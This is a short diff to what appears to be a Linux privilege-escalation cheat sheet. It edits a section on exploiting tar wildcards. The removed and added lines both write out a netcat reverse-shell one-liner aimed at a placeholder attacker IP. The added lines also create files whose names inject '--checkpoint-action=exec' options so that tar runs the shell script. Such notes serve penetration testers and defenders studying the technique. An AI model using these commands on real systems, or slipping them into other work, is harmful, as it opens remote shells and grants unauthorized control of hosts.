@@ -39,10 +39,9 @@ ls -al /usr/bin/ | grep -i suid-binary
 # Exploit tar wildcards
 https://www.helpnetsecurity.com/2014/06/27/exploiting-wildcards-on-linux/
 ```
-echo "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc <your ip>
-1234 >/tmp/f" > shell.sh
-touch "/var/www/html/--checkpoint-action=exec=sh shell.sh"
-touch "/var/www/html/--checkpoint=1"
+echo "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc <attack ip> 4242 >/tmp/f" > shell.sh
+touch "/absolute/path/that/writable/--checkpoint-action=exec=sh shell.sh"
+touch "/absolute/path/that/writable/--checkpoint=1"
 ```
 
 # Login with another user
